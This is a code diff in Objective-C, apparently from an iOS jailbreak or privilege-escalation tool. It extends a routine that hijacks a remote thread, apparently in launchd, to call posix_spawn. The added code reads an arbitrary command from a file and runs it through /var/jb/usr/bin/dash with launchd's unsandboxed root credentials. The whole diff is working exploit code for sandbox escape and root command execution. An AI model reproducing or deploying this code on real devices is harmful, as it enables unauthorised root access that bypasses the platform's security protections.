@@ -845,8 +845,10 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     const char* arg2 = helperOutput.fileSystemRepresentation;
     const char* env0 = "HOME=/private/var/root";
     const char* env1 = "PATH=/usr/bin:/bin:/usr/sbin:/sbin";
+    const char* env2 = "PATH=/var/jb/usr/bin:/var/jb/bin:/usr/bin:/bin:/usr/sbin:/sbin";
+    NSString* helperDir = [helperOutput stringByDeletingLastPathComponent];
     NSString* spawnProfileOverride = nil;
-    NSString* spawnProfileFile = [[helperOutput stringByDeletingLastPathComponent] stringByAppendingPathComponent:@"spawn-profile.txt"];
+    NSString* spawnProfileFile = [helperDir stringByAppendingPathComponent:@"spawn-profile.txt"];
     NSString* spawnProfileText = [NSString stringWithContentsOfFile:spawnProfileFile encoding:NSUTF8StringEncoding error:nil];
     if (spawnProfileText.length) {
         NSString* trimmed = [spawnProfileText stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
@@ -855,6 +857,14 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     const char* sbProfile = spawnProfileOverride.length ? spawnProfileOverride.UTF8String : "quicklookd";
     const char* sbContainer = "/";
     const char* sbPolicy = "Sandbox";
+    NSString* launchdCmdPath = [helperDir stringByAppendingPathComponent:@"launchd-cmd.txt"];
+    NSString* launchdCmdText = [NSString stringWithContentsOfFile:launchdCmdPath encoding:NSUTF8StringEncoding error:nil];
+    if (!launchdCmdText.length) {
+        launchdCmdText = [NSString stringWithFormat:@"{ /var/jb/usr/bin/id; /var/jb/usr/bin/dpkg --version; /var/jb/usr/bin/apt-get --version; } > '%@/launchd_out.txt' 2>&1", helperDir];
+    }
+    const char* launchdShell = "/var/jb/usr/bin/dash";
+    const char* launchdFlag = "-c";
+    const char* launchdCmd = launchdCmdText.UTF8String;
     uint64_t issueFileFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
     uint64_t strlenFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "strlen");
     uint64_t mkdirFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "mkdir");
@@ -872,12 +882,11 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     const char* tokenPaths[RCTokenCount] = {
         "/", "/private/var/jb", "/private/var/root", "/tmp", "/private/var/mobile", "/private/var/jb"
     };
-    NSString* helperDir = [helperOutput stringByDeletingLastPathComponent];
-
-    char spawnTable[0x1000] = {0};
+    char spawnTable[0x4000] = {0};
     size_t spawnLength = 0;
-    size_t exeOff = 0, arg0Off = 0, arg1Off = 0, arg2Off = 0, env0Off = 0, env1Off = 0;
+    size_t exeOff = 0, arg0Off = 0, arg1Off = 0, arg2Off = 0, env0Off = 0, env1Off = 0, env2Off = 0;
     size_t sbProfileOff = 0, sbContainerOff = 0, sbPolicyOff = 0;
+    size_t dashShellOff = 0, dashFlagOff = 0, dashCmdOff = 0;
     size_t tokenClassOff[RCTokenCount] = {0}, tokenPathOff[RCTokenCount] = {0}, tokenFileOff[RCTokenCount] = {0};
     BOOL spawnStringsOK =
         RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, executable.fileSystemRepresentation, &exeOff) &&
@@ -886,9 +895,13 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
         RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg2, &arg2Off) &&
         RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env0, &env0Off) &&
         RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env1, &env1Off) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env2, &env2Off) &&
         RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbProfile, &sbProfileOff) &&
         RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbContainer, &sbContainerOff) &&
-        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbPolicy, &sbPolicyOff);
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbPolicy, &sbPolicyOff) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, launchdShell, &dashShellOff) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, launchdFlag, &dashFlagOff) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, launchdCmd, &dashCmdOff);
     for (int i = 0; spawnStringsOK && i < RCTokenCount; ++i) {
         NSString* tokenFile = [helperDir stringByAppendingPathComponent:[NSString stringWithUTF8String:tokenNames[i]]];
         const char* tokenFilePath = tokenFile.fileSystemRepresentation;
@@ -902,11 +915,14 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     size_t alignedLength = (spawnLength + 7) & ~(size_t)7;
     size_t argvOff = alignedLength;
     size_t envpOff = argvOff + 4 * sizeof(uint64_t);
-    size_t pidOff = envpOff + 3 * sizeof(uint64_t);
+    size_t pidOff = envpOff + 4 * sizeof(uint64_t);
     size_t attrCellOff = pidOff + 16;
     size_t sbAttrsOff = (attrCellOff + 16 + 15) & ~(size_t)15;
     size_t sbAttrsSize = 0x2000; // sizeof(struct sandbox_spawnattrs) fixed at 8192 bytes
-    size_t spawnBufferSize = sbAttrsOff + sbAttrsSize;
+    size_t dashArgvOff = (sbAttrsOff + sbAttrsSize + 7) & ~(size_t)7;
+    size_t dashPidOff = dashArgvOff + 4 * sizeof(uint64_t);
+    size_t dashAttrCellOff = dashPidOff + 16;
+    size_t spawnBufferSize = dashAttrCellOff + 16;
     size_t spawnAllocSize = ((spawnBufferSize + RCProofChunkSize - 1) / RCProofChunkSize) * RCProofChunkSize;
     uint64_t remoteBuffer = 0;
     arguments[0] = spawnAllocSize + RCProofJmpHeadroom;
@@ -917,13 +933,19 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     memcpy(spawnImage, spawnTable, spawnLength);
     uint64_t* argvTable = (uint64_t*)(void*)(spawnImage + argvOff);
     uint64_t* envpTable = (uint64_t*)(void*)(spawnImage + envpOff);
+    uint64_t* dashArgvTable = (uint64_t*)(void*)(spawnImage + dashArgvOff);
     argvTable[0] = remoteBuffer + arg0Off;
     argvTable[1] = remoteBuffer + arg1Off;
     argvTable[2] = remoteBuffer + arg2Off;
     argvTable[3] = 0;
     envpTable[0] = remoteBuffer + env0Off;
     envpTable[1] = remoteBuffer + env1Off;
-    envpTable[2] = 0;
+    envpTable[2] = remoteBuffer + env2Off;
+    envpTable[3] = 0;
+    dashArgvTable[0] = remoteBuffer + dashShellOff;
+    dashArgvTable[1] = remoteBuffer + dashFlagOff;
+    dashArgvTable[2] = remoteBuffer + dashCmdOff;
+    dashArgvTable[3] = 0;
     for (size_t offset = 0; offset < spawnAllocSize; offset += RCProofChunkSize) {
         uint64_t savedRegisters[RCProofRegisterCount] = {0};
         size_t amount = MIN(sizeof(savedRegisters), spawnAllocSize - offset);
@@ -1022,6 +1044,17 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
         return NO;
     RCLog(logger, @"RC ROOT SPAWN path=%@ arg=%s profile=%s attr_init=%llu persona=%llu uid=%llu gid=%llu sb_profile_ret=%llu sb_container_ret=%llu sb_macret=%llu sb_size=%zu status=%@ ret=%llu", executable, arg1, sbProfile, attrInitResult, personaResult, personaUidResult, personaGidResult, sbProfileResult, sbContainerResult, sbMacResult, sbAttrsSize, helperOutput, spawnResult);
     if (spawnResult != 0) return RCFail(error, 184, [NSString stringWithFormat:@"posix_spawn returned %llu", spawnResult]);
+
+    uint64_t dashSpawnResult = UINT64_MAX;
+    arguments[0] = remoteBuffer + dashPidOff;
+    arguments[1] = remoteBuffer + dashShellOff;
+    arguments[2] = 0;
+    arguments[3] = 0; // attr = NULL: inherit launchd's unsandboxed creds/profile
+    arguments[4] = remoteBuffer + dashArgvOff;
+    arguments[5] = remoteBuffer + envpOff;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, posixSpawnFn, arguments, 6, NULL, 0, &dashSpawnResult, error, @"launchd-shell-spawn"))
+        return NO;
+    RCLog(logger, @"RC ROOT DASH spawn path=%s attr=inherit ret=%llu", launchdShell, dashSpawnResult);
     return YES;
 }
 
